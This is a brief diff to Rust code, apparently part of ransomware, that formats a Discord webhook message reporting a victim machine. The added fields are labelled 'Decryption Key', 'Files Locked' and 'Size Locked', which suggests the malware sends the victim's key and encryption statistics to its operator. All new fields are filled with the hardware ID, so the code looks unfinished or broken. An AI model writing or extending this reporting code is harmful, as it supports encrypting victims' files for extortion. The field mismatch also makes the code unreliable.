@@ -112,8 +112,10 @@ impl DiscordWebhook {
                 "title": "Machine Information",
                 "color": 0x3D2022,
                 "fields": [
-                    { "name": "Machine Identifier", "value": &p.machine_identifier, "inline": false },
-                    { "name": "HWID", "value": &p.machine_hardware_id, "inline": false }
+                    { "name": "Device Hardware ID", "value": &p.machine_hardware_id, "inline": false },
+                    { "name": "Decryption Key", "value": &p.machine_hardware_id, "inline": false },
+                    { "name": "Files Locked", "value": &p.machine_hardware_id, "inline": false },
+                    { "name": "Size Locked", "value": &p.machine_hardware_id, "inline": false }
                 ]
             }]
         });
